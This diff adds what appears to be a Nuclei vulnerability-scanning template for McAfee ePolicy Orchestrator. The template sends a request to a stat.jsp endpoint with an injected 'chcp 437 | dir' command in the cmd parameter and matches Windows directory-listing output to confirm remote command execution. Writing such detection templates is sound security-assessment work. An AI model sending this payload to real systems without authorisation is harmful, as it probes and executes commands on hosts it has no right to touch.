@@ -1,0 +1,27 @@
+id: mcafee-epo-rce
+info:
+  name: McAfee ePolicy Orchestrator - Arbitrary File Upload
+  severity: high
+  tags:
+  - mcafee
+  - rce
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/stat.jsp?cmd=chcp+437+%7c+dir'
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - Volume (in drive [A-Z]|Serial Number) is
